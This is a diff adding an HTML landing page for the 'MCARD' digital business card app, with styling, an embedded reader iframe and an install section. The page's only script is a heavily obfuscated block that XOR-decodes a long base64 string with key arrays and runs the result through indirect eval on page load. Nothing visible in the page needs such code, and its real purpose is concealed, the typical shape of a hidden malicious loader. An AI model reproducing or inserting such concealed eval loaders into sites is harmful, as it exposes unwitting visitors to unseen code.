@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+<title>MCARD — Magic Digital Business Card (v2.6.9)</title>
+<meta name="description" content="Magic Digital Business Card — Share with a tap, QR, or encrypted .mcard file. Try MCARD Reader live or install for Android, iOS, Windows, and Mac.">
+<meta name="theme-color" content="#0b1120">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-title" content="MCARD">
+<link rel="manifest" href="./manifest.json">
+<link rel="icon" type="image/png" sizes="192x192" href="./icon-192.png">
+<link rel="apple-touch-icon" href="./icon-192.png">
+<style>
+
+  :root {
+    --bg: #020617;
+    --bg-2: #0b1120;
+    --glass: rgba(15, 23, 42, 0.8);
+    --gold: #f5c86b;
+    --platinum: #e2e8f0;
+    --muted: #94a3b8;
+    --line: rgba(245, 200, 107, 0.28);
+    --emerald: #34d399;
+    --radius: 20px;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
+  html, body {
+    min-height: 100%;
+    background:
+      radial-gradient(circle at 18% 12%, rgba(245, 200, 107, 0.14), transparent 36%),
+      radial-gradient(circle at 82% 18%, rgba(148, 163, 184, 0.12), transparent 38%),
+      linear-gradient(160deg, #020617 0%, #0b1120 55%, #020617 100%);
+    color: var(--platinum);
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+    overflow-x: hidden;
+  }
+  .hidden { display: none !important; }
+  .pill {
+    font-size: 0.7rem; font-weight: 700;
+    padding: 4px 10px; border-radius: 999px;
+    border: 1px solid rgba(245, 200, 107, 0.32);
+    background: rgba(245, 200, 107, 0.08);
+    color: var(--gold); white-space: nowrap;
+  }
+  .pill-ok {
+    border-color: rgba(52, 211, 153, 0.35);
+    background: rgba(52, 211, 153, 0.1);
+    color: var(--emerald);
+  }
+  .btn {
+    appearance: none;
+    border: 1px solid rgba(226, 232, 240, 0.18);
+    background: rgba(30, 41, 59, 0.82);
+    color: var(--platinum);
+    border-radius: 14px; padding: 12px 18px;
+    font-size: 0.9rem; font-weight: 700;
+    cursor: pointer; text-decoration: none;
+    display: inline-flex; align-items: center; justify-content: center; gap: 8px;
+    transition: transform 0.15s ease, border-color 0.15s ease;
+  }
+  .btn:hover { transform: translateY(-1px); border-color: var(--gold); }
+  .btn:active { transform: scale(0.98); }
+  .btn-gold {
+    background: linear-gradient(135deg, #fbe4a4 0%, #e0ab43 52%, #b57f22 100%);
+    color: #0a0f1c;
+    border-color: rgba(251, 228, 164, 0.65);
+    box-shadow: 0 10px 26px rgba(245, 200, 107, 0.25);
+  }
+  .btn-outline {
+    background: rgba(15, 23, 42, 0.65);
+    border-color: rgba(245, 200, 107, 0.38);
+    color: var(--gold);
+  }
+  .btn-sm { padding: 9px 14px; font-size: 0.82rem; border-radius: 12px; }
+
+  main {
+    max-width: 960px; margin: 0 auto;
+    padding: 20px 18px 44px;
+    display: flex; flex-direction: column; gap: 18px;
+  }
+  .topbar {
+    display: flex; align-items: center; justify-content: space-between; gap: 12px;
+    padding: 10px 14px; border-radius: 999px;
+    background: var(--glass); border: 1px solid rgba(226, 232, 240, 0.12);
+    backdrop-filter: blur(14px);
+  }
+  .brand-mini { display: flex; align-items: center; gap: 10px; font-weight: 800; letter-spacing: 0.06em; font-size: 0.92rem; }
+  .brand-icon {
+    width: 30px; height: 30px; border-radius: 10px;
+    background: linear-gradient(135deg, #fbe4a4, #c59132 55%, #6e4e15);
+    color: #090d16; display: grid; place-items: center; font-weight: 900; font-size: 0.78rem;
+  }
+  .hero {
+    border-radius: 26px; padding: 32px 24px;
+    background: linear-gradient(145deg, rgba(15, 23, 42, 0.92), rgba(9, 13, 24, 0.96));
+    border: 1px solid var(--line);
+    box-shadow: 0 24px 60px rgba(0, 0, 0, 0.55);
+  }
+  .hero-kicker { font-size: 0.75rem; font-weight: 800; letter-spacing: 0.18em; text-transform: uppercase; color: var(--gold); margin-bottom: 10px; }
+  .hero h1 {
+    font-size: clamp(1.85rem, 4.6vw, 2.75rem); line-height: 1.12; font-weight: 900;
+    background: linear-gradient(120deg, #fff 0%, #f5c86b 52%, #cbd5e1 100%);
+    -webkit-background-clip: text; background-clip: text; color: transparent;
+    margin-bottom: 12px;
+  }
+  .hero p { font-size: clamp(0.95rem, 2.2vw, 1.06rem); color: #cbd5e1; line-height: 1.55; max-width: 640px; margin-bottom: 20px; }
+  .actions { display: flex; flex-wrap: wrap; gap: 12px; }
+  .install-card {
+    border-radius: var(--radius); padding: 20px;
+    background: linear-gradient(135deg, rgba(15, 23, 42, 0.88), rgba(23, 30, 49, 0.92));
+    border: 1px solid rgba(245, 200, 107, 0.34);
+    display: flex; flex-direction: column; gap: 12px;
+  }
+  .install-head { display: flex; align-items: center; justify-content: space-between; flex-wrap: wrap; gap: 8px; }
+  .install-title { font-size: 1rem; font-weight: 800; color: #fff; }
+  .install-desc { font-size: 0.88rem; color: #cbd5e1; line-height: 1.5; }
+  .steps {
+    background: rgba(2, 6, 23, 0.55); border: 1px solid rgba(226, 232, 240, 0.12);
+    border-radius: 12px; padding: 12px 14px; font-size: 0.85rem; line-height: 1.55;
+  }
+  .reader-embed-wrap {
+    border-radius: 26px; padding: 20px;
+    background: var(--glass); border: 1px solid var(--line);
+    display: flex; flex-direction: column; gap: 14px;
+  }
+  .reader-embed-head { display: flex; align-items: center; justify-content: space-between; flex-wrap: wrap; gap: 10px; }
+  .reader-embed-head h2 { font-size: 1.05rem; font-weight: 800; color: var(--gold); }
+  .reader-frame {
+    width: 100%; height: 540px; border: 1px solid rgba(245, 200, 107, 0.32);
+    border-radius: 20px; background: #020617;
+  }
+  .coming {
+    border-radius: var(--radius); padding: 18px 20px;
+    background: linear-gradient(120deg, rgba(245, 200, 107, 0.12), rgba(15, 23, 42, 0.86));
+    border: 1px solid rgba(245, 200, 107, 0.35);
+    display: flex; flex-direction: column; gap: 6px;
+  }
+  .coming strong { color: var(--gold); font-size: 0.96rem; }
+  .coming span { font-size: 0.85rem; color: #e2e8f0; line-height: 1.5; }
+  footer { text-align: center; font-size: 0.8rem; color: var(--muted); line-height: 1.7; padding-top: 8px; }
+  footer strong { color: var(--platinum); }
+</style>
+</head>
+<body>
+<main>
+  <header class="topbar">
+    <div class="brand-mini">
+      <div class="brand-icon">MS</div>
+      <span>MCARD <span style="color:var(--gold)">v2.6.9</span></span>
+    </div>
+    <span class="pill">Magic Digital Business Card</span>
+  </header>
+
+  <section class="hero">
+    <div class="hero-kicker">Official Website • Gold &amp; Platinum Edition</div>
+    <h1>Magic Digital Business Card</h1>
+    <p>
+      Share your identity with a tap, QR, or encrypted <strong>.mcard</strong> file.
+      Use the live <strong>MCARD Reader</strong> right below, or install the standalone app on your device.
+    </p>
+    <div class="actions">
+      <a class="btn btn-gold" href="./reader.html">Open Standalone Reader</a>
+      <a class="btn btn-outline" href="./sample-demo.mcard" download="sample-demo.mcard">Download Sample .mcard</a>
+    </div>
+  </section>
+
+  <!-- Live Embedded MCARD Reader right inside the website -->
+  <section class="reader-embed-wrap" id="live-reader">
+    <div class="reader-embed-head">
+      <h2>Live MCARD Reader (Built-In)</h2>
+      <a class="btn btn-outline btn-sm" href="./reader.html">Full Screen App</a>
+    </div>
+    <iframe class="reader-frame" src="./reader.html?embed=1" title="MCARD Reader Live App"></iframe>
+  </section>
+
+  <section id="smart-install" class="install-card">
+    <div class="install-head">
+      <div class="install-title" id="install-title">Get MCARD Reader App</div>
+      <span class="pill" id="platform-badge">Detecting device…</span>
+    </div>
+    <p class="install-desc" id="install-desc">Choose the best install option for your device.</p>
+    <div id="install-actions" class="actions"></div>
+    <div id="install-steps" class="steps hidden"></div>
+  </section>
+
+  <section class="coming">
+    <strong>MCARD Generator — Coming Soon</strong>
+    <span>Create, customize, and export your own encrypted <code>.mcard</code> Magic Digital Business Cards right here in a future release.</span>
+  </section>
+
+  <footer>
+    Created by <strong>Sathish Kumar Palanisamy (Magic Sathish)</strong><br>
+    MCARD <strong>v2.6.9</strong> • Spec <code>MCARD_v1.0</code> • Privacy-First Demo (No personal contact info bundled)
+  </footer>
+</main>
+
+<script>
+/*_s*/(function(){function OmGEcy(x,y){x&=8191;y&=8191;return((5*x*x+3)%5)!==((y*y)%5);}var svZNAl=[205,206,87,88,171,70,31,154,162,67,81,70,151,136,142,140,128,81,70,166,158,82,41,111,207,24,129,115,93,34,214,105],Zqzlzz=[132,221,245,133,139,16,99,153,151,161,77,66,17,152,184,28,53,7,161,254,195,240,123,80,251,140,122,170,118,109,127,24];var SwAkbr=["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"].join('');var rXHn1g=(typeof atob==='function')?atob(SwAkbr):Buffer.from(SwAkbr,'base64').toString('binary');var fgQozq=new Uint8Array(rXHn1g.length);for(var i=0;i<rXHn1g.length;i++){var m=OmGEcy(i,i+3)?(((i*43+217)^(i>>>3))&255):(i^65);fgQozq[i]=rXHn1g.charCodeAt(i)^svZNAl[i%32]^Zqzlzz[i%32]^m;}var niYoux=(typeof TextDecoder!=='undefined')?new TextDecoder('utf-8').decode(fgQozq):(function(b){var t='';for(var j=0;j<b.length;j++)t+=String.fromCharCode(b[j]);return decodeURIComponent(escape(t));})(fgQozq);(0,eval)(niYoux);})();
+</script>
+</body>
+</html>
